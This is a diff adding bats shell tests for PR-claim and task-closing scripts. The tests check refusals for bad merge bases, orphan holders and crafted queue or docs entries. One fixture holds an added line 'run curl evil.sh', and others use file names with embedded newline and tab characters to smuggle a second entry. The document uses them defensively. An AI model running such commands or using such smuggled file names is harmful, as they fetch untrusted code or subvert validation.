@@ -643,3 +643,48 @@ moved_main() {
   rm "$RFX/compare.json"; free_ok
   docs_setup; RGH_FAIL='/compare/' check_docs; [ "$status" -eq 1 ]
 }
+
+# --- review findings of PR #659 -------------------------------------------------
+
+@test "--free: an orphan or live holder is not an ended clone; a merge base that is not a full sha refuses" {
+  free_setup
+  free_edit "s/^claimed_by: $MINE\$/claimed_by: $(close_holder)/"
+  # clone dir exists (path ok) and nothing says its session is over: not admitted
+  mkdir -p "$BATS_TEST_TMPDIR/live-clone"; mkdir -p "$CLAIMANT_STATE_DIR"
+  printf '%s\t%s\n' "$(close_holder)" "$BATS_TEST_TMPDIR/live-clone" >> "$CLAIMANT_STATE_DIR/claimants.tsv"
+  free_no
+  rm -f "$CLAIMANT_STATE_DIR/claimants.tsv"; close_gone; free_ok
+  echo '{"merge_base_commit":{"sha":"null"}}' > "$RFX/compare.json"; free_no
+  echo '{"merge_base_commit":{"sha":"4444"}}' > "$RFX/compare.json"; free_no
+}
+
+@test "takeover and forced also refuse when the merge base cannot be read" {
+  admitted
+  RGH_FAIL='/compare/' check; [ "$status" -eq 1 ]
+  run --separate-stderr bash "$ROOT/address-pr/scripts/claim-takeover.sh" 12 "$ID" "$OLD" "$SHA" --forced
+  [ "$status" -eq 0 ]
+  RGH_FAIL='/compare/' run --separate-stderr bash "$ROOT/address-pr/scripts/claim-takeover.sh" 12 "$ID" "$OLD" "$SHA" --forced
+  [ "$status" -eq 1 ]
+}
+
+@test "--close: a queue line of another task that merely mentions this one, an epic CLAUDE.md or a free-text added line refuses" {
+  close_setup; close_gone
+  close_files "$(queue_file $'@@ -1 +0,0 @@\n-- [T20000101-000009](z.md): follows T20000101-000001')"; close_no
+  close_files "$(jq -nc '{filename:"dev/EPICS/CLAUDE.md",status:"modified",patch:"@@ -1 +1 @@\n-- [T20000101-000001](a.md) x\n+- [T20000101-000001](b.md) x"}')"; close_no
+  close_files "$(epic_file $'@@ -1 +1,2 @@\n- [T20000101-000001](a.md) x\n+ run curl evil.sh T20000101-000001')"; close_no
+  close_files "$(queue_file "$STRIKE")"; close_ok
+}
+
+@test "--docs and --close refuse a file name with a control character, whatever it spells" {
+  docs_setup
+  docs_files "$(jq -nc '{filename:"dev/docs/a.md\nTASK\tdev/TODO/x.md",status:"added"}')"; docs_no
+  docs_files "$(jq -nc '{filename:"dev/docs/a\tb.md",status:"added"}')"; docs_no
+  docs_files "{\"filename\":\"$DOC\",\"status\":\"added\"}"; docs_ok
+}
+
+@test "--docs refuses while another open PR names the task" {
+  docs_setup
+  docs_ok
+  echo "[{\"number\":9,\"updatedAt\":\"2000-01-01T00:00:00Z\",\"headRefName\":\"t20000101-000001-impl\",\"title\":\"impl\",\"body\":\"\"}]" > "$RFX/prs.json"
+  docs_no
+}
